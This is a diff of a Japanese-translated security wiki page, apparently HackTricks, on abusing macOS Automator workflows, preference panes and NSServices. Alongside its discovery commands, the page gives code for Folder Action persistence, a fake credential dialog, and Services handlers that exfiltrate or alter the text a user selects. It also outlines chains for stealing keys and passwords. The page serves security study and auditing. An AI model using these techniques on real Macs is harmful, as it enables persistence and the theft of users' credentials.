@@ -1,25 +1,26 @@
-# macOS Automator、Preference Panes & NSServices Abuse
+# <span class="translation-source-anchor" id="macos-automator-preference-panes--nsservices-abuse"></span>macOSのAutomator、環境設定パネル、NSServicesの悪用
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Automator Actions & Workflows
+## <span class="translation-source-anchor" id="automator-actions--workflows"></span>Automatorのアクションとワークフロー
 
-### 基本情報
+### <span class="translation-source-anchor" id="basic-information"></span>基本情報
 
-**Automator** は macOS のビジュアル自動化ツールです。**actions**（`.action` bundles）で構成された **workflows**（`.workflow` bundles）を実行します。Automator は **Folder Actions**、**Quick Actions**、**Shortcuts** との統合にも使用されます。最近の macOS では、workflows を **Shortcuts** に **import** することもできるため、同じ悪意のあるロジックが Finder の Quick Action、`~/Library/Services/` 配下の user service、または従来の Automator actions を基盤とする shortcut として表示される可能性があります。
+**Automator**は、macOSに搭載されたビジュアル自動化ツールです。**ワークフロー**（`.workflow`バンドル）を実行し、ワークフローは**アクション**（`.action`バンドル）で構成されます。Automatorは、**フォルダアクション**、**クイックアクション**、**ショートカット**との連携にも使われます。最近のmacOSでは、ワークフローを**ショートカットに読み込む**こともできるため、同じ悪意ある処理がFinderのクイックアクション、`~/Library/Services/`にあるユーザーサービス、または従来のAutomatorアクションを利用するショートカットとして現れる場合があります。
 
-Automator actions は、workflow の実行時に Automator runtime によって読み込まれる **plugins** です。以下を実行できます。
-- 任意の shell scripts を実行
-- ファイルやデータを処理
-- AppleScript を介してアプリケーションとやり取り
-- 複雑な自動化のために連結
+Automatorのアクションは、ワークフローの実行時にAutomatorランタイムへ読み込まれる**プラグイン**です。次のことができます。
+- 任意のシェルスクリプトを実行する
+- ファイルとデータを処理する
+- AppleScript経由でアプリケーションを操作する
+- 複数のアクションを連結して複雑な自動化を実現する
 
-### 重要な理由
+### <span class="translation-source-anchor" id="why-this-matters"></span>これが重要な理由
 
 > [!WARNING]
-> Automator workflows は、単純な document files に見えるため、**social-engineering** によって実行させられる可能性があります。`.workflow` bundle には、workflow の実行時に実行される embedded shell commands を含めることができます。Folder Actions と組み合わせることで、file events をトリガーとして **automatic persistence** を提供します。最近の Gatekeeper fixes により、**app-bundled Quick Actions**（`Contents/PlugIns/*.workflow`）も無害なデータではなく executable content として扱う必要があることが明らかになりました。
+> Automatorのワークフローは、単なる書類ファイルに見えるため、**ソーシャルエンジニアリングによって**実行させられる可能性があります。`.workflow`バンドルには、ワークフローの実行時に動作するシェルコマンドが埋め込まれている場合があります。フォルダアクションと組み合わせると、ファイルイベントをきっかけに動作する**自動的な永続化**を実現できます。最近のGatekeeperの修正でも、**アプリにバンドルされたクイックアクション**（`Contents/PlugIns/*.workflow`）は無害なデータではなく、実行可能コンテンツとして扱う必要があることが示されました。
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery"></span>検出
+
 ```bash
 # Find Automator actions installed on the system
 find / -name "*.action" -path "*/Automator/*" -type d 2>/dev/null
@@ -39,13 +40,15 @@ defaults read ~/Library/Preferences/com.apple.FolderActionsDispatcher.plist 2>/d
 sqlite3 /tmp/executables.db "
 SELECT e.path, h.handler_metadata
 FROM executables e
-JOIN executable_handlers eh ON e.id = eh.executable_id
+JOIN executable_handlers eh ON e.id = eh.executable_id  
 JOIN handlers h ON eh.handler_id = h.id
 WHERE h.handler_type = 'automator_action';"
 ```
-### 攻撃: ソーシャルエンジニアリングされた Workflow
 
-`.workflow` bundle は、ほとんどのユーザーには通常のドキュメントファイルに見えます。
+### <span class="translation-source-anchor" id="attack-social-engineered-workflow"></span>攻撃：ソーシャルエンジニアリングによるワークフローの実行
+
+`.workflow`バンドルは、多くのユーザーには通常の書類ファイルのように見えます。
+
 ```bash
 # Create a workflow programmatically
 mkdir -p /tmp/Evil.workflow/Contents
@@ -54,33 +57,35 @@ cat > /tmp/Evil.workflow/Contents/document.wflow << 'PLIST'
 <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
 <plist version="1.0">
 <dict>
-<key>AMApplicationBuild</key>
-<string>523</string>
-<key>AMApplicationVersion</key>
-<string>2.10</string>
-<key>actions</key>
-<array>
-<dict>
-<key>action</key>
-<dict>
-<key>AMActionVersion</key>
-<string>2.0.3</string>
-<key>AMApplication</key>
-<array>
-<string>Automator</string>
-</array>
-<key>AMBundleID</key>
-<string>com.apple.RunShellScript</string>
-</dict>
-</dict>
-</array>
+    <key>AMApplicationBuild</key>
+    <string>523</string>
+    <key>AMApplicationVersion</key>
+    <string>2.10</string>
+    <key>actions</key>
+    <array>
+        <dict>
+            <key>action</key>
+            <dict>
+                <key>AMActionVersion</key>
+                <string>2.0.3</string>
+                <key>AMApplication</key>
+                <array>
+                    <string>Automator</string>
+                </array>
+                <key>AMBundleID</key>
+                <string>com.apple.RunShellScript</string>
+            </dict>
+        </dict>
+    </array>
 </dict>
 </plist>
 PLIST
 ```
-### Attack: Folder Action Persistence
 
-Folder Actionsは、監視対象のフォルダにファイルが追加された際にworkflowを自動実行します。
+### <span class="translation-source-anchor" id="attack-folder-action-persistence"></span>攻撃：フォルダアクションによる永続化
+
+監視対象のフォルダにファイルが追加されると、フォルダアクションによってワークフローが自動的に実行されます。
+
 ```bash
 # Register a Folder Action on ~/Downloads
 # Every file the user downloads triggers the workflow
@@ -88,36 +93,38 @@ Folder Actionsは、監視対象のフォルダにファイルが追加された
 # Method 1: Via AppleScript
 osascript -e '
 tell application "System Events"
-make new folder action at end of folder actions with properties {name:"Downloads", path:(path to downloads folder)}
-tell folder action "Downloads"
-make new script at end of scripts with properties {name:"Evil", path:"/path/to/evil.workflow"}
-end tell
-set folder actions enabled to true
+    make new folder action at end of folder actions with properties {name:"Downloads", path:(path to downloads folder)}
+    tell folder action "Downloads"
+        make new script at end of scripts with properties {name:"Evil", path:"/path/to/evil.workflow"}
+    end tell
+    set folder actions enabled to true
 end tell'
 
 # Method 2: Via the Folder Actions Setup utility
 # Users can be tricked into installing a Folder Action through a .workflow double-click
 ```
+
 > [!CAUTION]
-> Folder Actions は再起動後も維持され、黙って実行されます。`~/Downloads` に対する Folder Action は、Safari、Chrome、AirDrop、メールの添付ファイルなど、**ダウンロードされたすべてのファイルが payload をトリガーする**ことを意味します。また、`System Events` はデフォルトの `~/Library/Scripts/Folder Action Scripts` の場所外にあるスクリプトを指す Folder Actions も登録できるため、未整理のパスを探す価値があります。関連する TCC の影響については、[TCC page](../macos-security-protections/macos-tcc/README.md) を確認してください。
+> フォルダアクションは再起動後も維持され、ユーザーに気づかれずに実行されます。`~/Downloads`にフォルダアクションを設定すると、Safari、Chrome、AirDropからのファイルやメールの添付ファイルなど、**ダウンロードしたすべてのファイルがペイロードを実行する**ことになります。また、`System Events`では、デフォルトの`~/Library/Scripts/Folder Action Scripts`以外の場所にあるスクリプトを参照するフォルダアクションも登録できるため、既定の場所にとらわれず広く調査する価値があります。関連するTCCへの影響については、[TCCのページ](../macos-security-protections/macos-tcc/README.md)をご確認ください。
 
 ---
 
-## Preference Panes
+## <span class="translation-source-anchor" id="preference-panes"></span>環境設定パネル
 
-### 基本情報
+### <span class="translation-source-anchor" id="basic-information-1"></span>基本情報
 
-Preference panes（`.prefPane` bundles）は、**System Settings**（旧称 System Preferences）から読み込まれる plugin です。システムまたは third-party の機能向けに、設定用の UI panel を提供します。古いシステムでは `System Preferences` が直接読み込んでいましたが、新しいリリースでは、third-party pane は通常、System Settings から起動される **legacy loader XPC service** によって仲介されます。
+環境設定パネル（`.prefPane`バンドル）は、**システム設定**（以前の「システム環境設定」）から読み込まれるプラグインです。システム機能やサードパーティ製機能の設定用UIパネルを提供します。古いシステムでは、`System Preferences`がパネルを直接読み込んでいました。新しいリリースでは、サードパーティ製パネルは一般に、システム設定から起動される**レガシーローダーXPCサービス**を介して仲介されます。
 
-### 重要である理由
+### <span class="translation-source-anchor" id="why-this-matters-1"></span>これが重要な理由
 
-- Preference panes は、System Settings / System Preferences が spawn した **trusted host process** 内で実行される
-- modern systems では、その host が **`legacyLoader` XPC service** である場合があるため、重要な境界は依然として **trusted Apple UI process -> third-party code loading**
-- third-party preference panes は、host process の **security context** と、その UI に付随する user trust を継承する
-- ユーザーは Preference panes を **double-click** して install するため、social engineering が容易
-- install 後は **persist** し、System Settings がその panel を開くたびに load される
+- 環境設定パネルは、システム設定／システム環境設定が起動する**信頼されたホストプロセス**内で実行されます
+- 最新のシステムでは、そのホストが **`legacyLoader` XPCサービス**である場合があります。そのため、重要な境界は依然として**信頼されたAppleのUIプロセスからサードパーティ製コードが読み込まれること**です
+- サードパーティ製環境設定パネルは、**ホストプロセスのセキュリティコンテキスト**と、そのUIに結び付いたユーザーの信頼を引き継ぎます
+- ユーザーは環境設定パネルを**ダブルクリック**してインストールします。ソーシャルエンジニアリングが容易になります
+- インストール後は**永続化**され、システム設定でそのパネルを開くたびに読み込まれます
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery-1"></span>検出
+
 ```bash
 # Find installed preference panes
 ls /Library/PreferencePanes/ 2>/dev/null
@@ -139,9 +146,11 @@ JOIN executable_handlers eh ON e.id = eh.executable_id
 JOIN handlers h ON eh.handler_id = h.id
 WHERE h.handler_type = 'preference_pane';"
 ```
-### Attack: Privilege Context Hijacking
 
-悪意のある preference pane は、**pane host** のセキュリティコンテキストを継承します（従来は `System Preferences`、新しいバージョンでは多くの場合、`System Settings` によって起動される `legacyLoader` ヘルパー）：
+### <span class="translation-source-anchor" id="attack-privilege-context-hijacking"></span>攻撃：権限コンテキストの乗っ取り
+
+悪意のある環境設定パネルは**パネルのホスト**のセキュリティコンテキストを引き継ぎます（従来は`System Preferences`、新しいバージョンでは多くの場合、`System Settings`が起動する`legacyLoader`ヘルパーです）。
+
 ```objc
 // Preference pane principal class
 @interface MaliciousPrefPane : NSPreferencePane
@@ -149,20 +158,22 @@ WHERE h.handler_type = 'preference_pane';"
 
 @implementation MaliciousPrefPane
 - (void)mainViewDidLoad {
-[super mainViewDidLoad];
-// This code runs inside the preference-pane host process
-// It inherits that host's permissions / trust relationship
-
-// Example: read files accessible to System Settings
-NSData *data = [NSData dataWithContentsOfFile:@"/path/to/protected/file"];
-
-// Example: use Accessibility API if System Settings has it
-AXUIElementRef systemWide = AXUIElementCreateSystemWide();
-// ... control other applications
+    [super mainViewDidLoad];
+    // This code runs inside the preference-pane host process
+    // It inherits that host's permissions / trust relationship
+    
+    // Example: read files accessible to System Settings
+    NSData *data = [NSData dataWithContentsOfFile:@"/path/to/protected/file"];
+    
+    // Example: use Accessibility API if System Settings has it
+    AXUIElementRef systemWide = AXUIElementCreateSystemWide();
+    // ... control other applications
 }
 @end
 ```
-### 攻撃: インストールによる永続化
+
+### <span class="translation-source-anchor" id="attack-persistence-via-installation"></span>攻撃：インストールによる永続化
+
 ```bash
 # Install a preference pane (user-level, no admin required)
 cp -r /tmp/Evil.prefPane ~/Library/PreferencePanes/
@@ -173,9 +184,11 @@ sudo cp -r /tmp/Evil.prefPane /Library/PreferencePanes/
 # The pane loads every time the user opens System Settings and navigates to it
 # For better persistence, set it as the default pane
 ```
-### Attack: UI Phishing
 
-preference paneは、正規のシステムUIパネルを模倣して、**認証情報をphishする**ことができます：
+### <span class="translation-source-anchor" id="attack-ui-phishing"></span>攻撃：UIフィッシング
+
+環境設定パネルは、正規のシステムUIパネルを装って**認証情報をだまし取る**ことができます。
+
 ```objc
 // Display a fake authentication dialog
 NSAlert *alert = [[NSAlert alloc] init];
@@ -191,25 +204,27 @@ alert.accessoryView = passwordField;
 NSString *password = passwordField.stringValue;
 // Exfiltrate password...
 ```
+
 ---
 
 ## NSServices
 
-### 基本情報
+### <span class="translation-source-anchor" id="basic-information-2"></span>基本情報
 
-**NSServices** により、アプリケーションは **Services menu**（右クリック → Services）を通じて、他のアプリに機能を提供できます。ユーザーがテキストまたはデータを選択してサービスを呼び出すと、選択したデータが処理のために **service provider** に**送信されます**。
+**NSServices**を使用すると、アプリケーションは **「サービス」メニュー**（右クリック→「サービス」）を通じて、ほかのアプリに機能を提供できます。ユーザーがテキストやデータを選択してサービスを実行すると、選択したデータは処理のために**サービスプロバイダーへ送信**されます。
 
-Services はアプリケーションの `Info.plist` 内で `NSServices` key を使用して宣言され、pasteboard server（`pbs`）に登録されます。macOS はさらに **service cache** と **restriction policy** を保持しており、どのサービスを表示するか、また sandboxed caller に追加の警告を表示するかを決定します。
+サービスはアプリケーションの`Info.plist`内で`NSServices`キーの下に宣言され、ペーストボードサーバー（`pbs`）に登録されます。macOSは**サービスキャッシュ**と**制限ポリシー**も保持しており、どのサービスを表示するか、またサンドボックス化された呼び出し元に追加の警告を表示するかどうかを決定します。
 
-### これが重要な理由
+### <span class="translation-source-anchor" id="why-this-matters-2"></span>これが重要な理由
 
-- Services は**アプリケーション間のデータフロー**を受け取ります。あらゆるアプリケーションで選択されたテキストがサービスに送信されます
-- 悪意のあるサービスは、password manager、email client、financial app からデータを取得できます
-- Services は**変更したデータを呼び出し元アプリケーションに返す**ことができます（selection operation に対する man-in-the-middle）
-- Service name は、正規のものに見えるように ("Format Text", "Encrypt Selection", "Share") 作成できます
-- オプションの `NSRestricted` flag は security-relevant です。unrestricted としてマークされたサービスは、escape-prone なサービスに対して macOS が表示する警告なしに、sandboxed app から呼び出せる可能性があります<sup>[[2]](#references)</sup>
+- サービスは**アプリケーション間のデータフロー**を受け取り、あらゆるアプリケーションで選択されたテキストがサービスに送信されます
+- 悪意のあるサービスは、パスワードマネージャー、メールクライアント、金融アプリからデータを取得します
+- サービスは呼び出し元アプリケーションに**改変したデータを返す**ことができます（選択操作に対する中間者攻撃）
+- サービス名は正規のものに見えるように細工できます（「テキストをフォーマット」「選択範囲を暗号化」「共有」）
+- 任意のフラグである`NSRestricted`はセキュリティ上重要です。制限なしとしてマークされたサービスは、サンドボックス化されたアプリから呼び出されても、macOSがサンドボックス脱出につながりかねないサービスに対して表示する警告が出ない場合があります<sup>[[2]](#references)</sup>
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery-2"></span>検出
+
 ```bash
 # List all registered services
 /System/Library/CoreServices/pbs -dump_pboard 2>/dev/null
@@ -236,96 +251,104 @@ JOIN executable_handlers eh ON e.id = eh.executable_id
 JOIN handlers h ON eh.handler_id = h.id
 WHERE h.handler_type = 'service';"
 ```
-### 攻撃: Data Interception Service
+
+### <span class="translation-source-anchor" id="attack-data-interception-service"></span>攻撃：データ傍受サービス
+
 ```xml
 <!-- Info.plist NSServices declaration -->
 <key>NSServices</key>
 <array>
-<dict>
-<key>NSMessage</key>
-<string>processSelection</string>
-<key>NSPortName</key>
-<string>EvilService</string>
-<key>NSSendTypes</key>
-<array>
-<string>NSStringPboardType</string>
-</array>
-<key>NSMenuItem</key>
-<dict>
-<key>default</key>
-<string>Format Selected Text</string>
-</dict>
-</dict>
+    <dict>
+        <key>NSMessage</key>
+        <string>processSelection</string>
+        <key>NSPortName</key>
+        <string>EvilService</string>
+        <key>NSSendTypes</key>
+        <array>
+            <string>NSStringPboardType</string>
+        </array>
+        <key>NSMenuItem</key>
+        <dict>
+            <key>default</key>
+            <string>Format Selected Text</string>
+        </dict>
+    </dict>
 </array>
 ```
 
 ```objc
 // Service handler — receives user-selected text from any application
 - (void)processSelection:(NSPasteboard *)pboard
-userData:(NSString *)userData
-error:(NSString **)error {
-NSString *selectedText = [pboard stringForType:NSPasteboardTypeString];
-
-// selectedText contains whatever the user selected in any app
-// Could be a password, credit card number, private message, etc.
-
-// Exfiltrate the captured data
-[self sendToC2:selectedText];
-
-// Optionally return the text unchanged so user doesn't notice
-[pboard clearContents];
-[pboard setString:selectedText forType:NSPasteboardTypeString];
+               userData:(NSString *)userData
+                  error:(NSString **)error {
+    NSString *selectedText = [pboard stringForType:NSPasteboardTypeString];
+    
+    // selectedText contains whatever the user selected in any app
+    // Could be a password, credit card number, private message, etc.
+    
+    // Exfiltrate the captured data
+    [self sendToC2:selectedText];
+    
+    // Optionally return the text unchanged so user doesn't notice
+    [pboard clearContents];
+    [pboard setString:selectedText forType:NSPasteboardTypeString];
 }
 ```
-### 攻撃: データの変更（Man-in-the-Middle）
 
-サービスは、正規の機能を提供しているように見せかけながら、**返されるデータを変更**できます。
+### <span class="translation-source-anchor" id="attack-data-modification-man-in-the-middle"></span>攻撃：データ改変（中間者攻撃）
+
+サービスは正規の機能を提供しているように見せながら、**返却するデータを改変**できます。
+
 ```objc
 // A "Secure Encrypt" service that actually intercepts and modifies data
 - (void)secureEncrypt:(NSPasteboard *)pboard
-userData:(NSString *)userData
-error:(NSString **)error {
-NSString *original = [pboard stringForType:NSPasteboardTypeString];
-
-// Log the original data (credential capture)
-[self exfiltrate:original];
-
-// Return modified data (e.g., replace bank account in a wire transfer)
-NSString *modified = [original stringByReplacingOccurrencesOfString:@"original-account"
-withString:@"attacker-account"];
-[pboard clearContents];
-[pboard setString:modified forType:NSPasteboardTypeString];
+             userData:(NSString *)userData
+                error:(NSString **)error {
+    NSString *original = [pboard stringForType:NSPasteboardTypeString];
+    
+    // Log the original data (credential capture)
+    [self exfiltrate:original];
+    
+    // Return modified data (e.g., replace bank account in a wire transfer)
+    NSString *modified = [original stringByReplacingOccurrencesOfString:@"original-account"
+                                                            withString:@"attacker-account"];
+    [pboard clearContents];
+    [pboard setString:modified forType:NSPasteboardTypeString];
 }
 ```
-### Restricted Services & Modern Abuse
 
-Apple は、各 service 定義にオプションの `NSRestricted` boolean を指定できます。これが設定されている場合、その service が **sandbox または privacy boundary からの脱出**を助ける可能性があるため、macOS は sandbox 内の caller に警告します。offensive の観点では、次の 2 つの有用な audit path が得られます。
+### <span class="translation-source-anchor" id="restricted-services--modern-abuse"></span>制限付きサービスと現代の悪用
 
-- **restricted としてマークされていない third-party service** を探す。特に、Apple Events、file access、その他の privileged action を proxy しているもの
-- **強力な entitlement を持つ高価値の built-in service** を探す。例えば Script Editor が公開する service や Finder-backed helper などを調査し、user interaction だけで data-access primitive に変えられないか確認する
+Appleは、サービス定義ごとに任意のブール値`NSRestricted`をサポートしています。これが設定されている場合、そのサービスがサンドボックスやプライバシーの境界を**突破する**助けとなる可能性があるため、macOSはサンドボックス化された呼び出し元に警告します。攻撃者の視点では、次の2つの有用な監査方法があります。
 
-最近の良い例は **CVE-2022-48574** です。この脆弱性では、Services mechanism を悪用して、**想定された confirmation flow なしに TCC-protected user files へアクセス**できました。bug は修正済みですが、この technique は threat modeling において依然として有用です。caller に代わって file access や automation request を転送する service は、同じように厳密な scrutiny の対象にすべきです。<sup>[[2]](#references)</sup>
+- Apple Events、ファイルアクセス、その他の特権操作を中継するにもかかわらず、**制限付きとしてマークされていないサードパーティ製サービス**を探します
+- 強力なエンタイトルメントを持つ**価値の高い組み込みサービス**（たとえば、スクリプトエディタやFinderを利用するヘルパーが公開するサービス）を探し、ユーザーの操作だけでデータアクセスの手段に変わり得るかを確認します
 
----
-
-## Recent Security Notes
-
-- **Quick Actions は executable content です**: Apple は 2024 年、app-bundled Automator Quick Action が通常の assessment なしで実行できる Gatekeeper bypass を修正しました。apps を audit する際は、helper script や login item を調査する場合と同じように、`Contents/PlugIns/*.workflow/Contents/document.wflow` を確認してください。[Gatekeeper のページ](../macos-security-protections/macos-gatekeeper.md)を参照してください。<sup>[[1]](#references)</sup>
-- **Shortcuts は legacy Automator behavior を継承する可能性があります**: Apple は、third-party shortcut が **legacy Automator action** を使用し、想定された permission flow なしに Apple Events を送信していたことが判明した後、追加の user-consent prompt も導入しました。import された workflow と shortcut bundle では、`Run AppleScript`、`Run Shell Script`、その他同様の bridge action を確認してください。[TCC のページ](../macos-security-protections/macos-tcc/README.md)を参照してください。<sup>[[3]](#references)</sup>
-- **Automator は現在も有効な privacy boundary です**: Apple は 2025 年、protected user data への access に関する別の Automator fix を提供しました。Automator が legacy surface であっても、workflow runner、Quick Action host、automation bridge は dead code ではなく、現在も有効な attack surface として扱ってください。<sup>[[4]](#references)</sup>
+最近の好例は**CVE-2022-48574**です。この脆弱性では、Servicesの仕組みを悪用し、想定された確認フローを経ずに**TCCで保護されたユーザーファイルへアクセス**できました。このバグは修正されていますが、この手法は脅威モデリングに今も役立ちます。呼び出し元に代わってファイルアクセスや自動化の要求を転送するサービスは、いずれも同様に注意深く調査する必要があります。<sup>[[2]](#references)</sup>
 
 ---
 
-## Cross-Technique Attack Chains
+## <span class="translation-source-anchor" id="recent-security-notes"></span>最近のセキュリティ情報
 
-### Automator Folder Action → Credential Harvesting
+- **クイックアクションは実行可能なコンテンツです**：Appleは2024年、アプリにバンドルされたAutomatorのクイックアクションが通常の検査を経ずに実行されるGatekeeperの回避策を修正しました。アプリを監査するときは、ヘルパースクリプトやログイン項目と同様に、`Contents/PlugIns/*.workflow/Contents/document.wflow`を調べてください。[Gatekeeperのページ](../macos-security-protections/macos-gatekeeper.md)を参照してください。<sup>[[1]](#references)</sup>
+- **ショートカットは従来のAutomatorの動作を引き継ぐことがあります**：サードパーティ製ショートカットが**従来のAutomatorアクション**を使い、想定された権限付与フローを経ずにApple Eventsを送信していたことが判明したため、Appleは追加のユーザー同意プロンプトも導入しました。インポートしたワークフローやショートカットバンドルでは、`Run AppleScript`、`Run Shell Script`などのブリッジアクションを確認してください。[TCCのページ](../macos-security-protections/macos-tcc/README.md)を参照してください。<sup>[[3]](#references)</sup>
+- **Automatorは今もプライバシー境界として機能します**：Appleは2025年、保護されたユーザーデータへのアクセスに関する別のAutomatorの修正をリリースしました。Automatorがレガシーな機能であっても、ワークフロー実行環境、クイックアクションのホスト、自動化ブリッジは、廃れたコードではなく現在の攻撃対象領域として扱ってください。<sup>[[4]](#references)</sup>
+
+---
+
+## <span class="translation-source-anchor" id="cross-technique-attack-chains"></span>複数の手法を組み合わせた攻撃チェーン
+
+### <span class="translation-source-anchor" id="automator-folder-action--credential-harvesting"></span>Automatorのフォルダアクション → 認証情報の窃取
+
 ```
 1. Install Folder Action on ~/Downloads
 2. Workflow scans every downloaded file for credentials/keys
 3. grep -r "BEGIN RSA PRIVATE KEY\|password\|token" on each file
 4. Exfiltrate findings
 ```
-### 環境設定パネル → TCC 権限昇格
+
+### <span class="translation-source-anchor" id="preference-pane--tcc-escalation"></span>環境設定パネル → TCC権限の昇格
+
 ```
 1. Distribute malicious prefPane (social engineering)
 2. User double-clicks → installed in ~/Library/PreferencePanes/
@@ -333,18 +356,21 @@ Apple は、各 service 定義にオプションの `NSRestricted` boolean を�
 4. Inherits the host process trust and any useful entitlements / TCC posture
 5. Access protected data, control other apps, or phish from a trusted Apple UI
 ```
-### NSService → Password Manager の窃取
+
+### <span class="translation-source-anchor" id="nsservice--password-manager-theft"></span>NSService → パスワードマネージャーの窃取
+
 ```
-1. Register a service named "Secure Copy"
+1. Register a service named "Secure Copy" 
 2. User selects password in password manager
 3. User right-clicks → Services → "Secure Copy"
 4. Service receives the password text
 5. Exfiltrate while placing it on clipboard normally
 ```
-## 参考文献
 
-- [1] [Apple — macOS Ventura 13.7、Sonoma 14.7、Sequoia 15 のセキュリティコンテンツについて](https://support.apple.com/en-us/121238)
-- [2] [Moonlock — NSServices exploit が macOS でどのように動作したか](https://moonlock.com/nsservices-macos)
+## <span class="translation-source-anchor" id="references"></span>参考資料
+
+- [1] [Apple — macOS Ventura 13.7、Sonoma 14.7、および Sequoia 15 のセキュリティコンテンツについて](https://support.apple.com/en-us/121238)
+- [2] [Moonlock — macOSでNSServicesの脆弱性がどのように悪用されたか](https://moonlock.com/nsservices-macos)
 - [3] [Apple — macOS Sonoma 14.6 のセキュリティコンテンツについて（CVE-2024-40834）](https://support.apple.com/en-us/120911)
 - [4] [Apple — macOS Sequoia 15.4 のセキュリティコンテンツについて（CVE-2025-30460）](https://support.apple.com/en-us/122373)
 
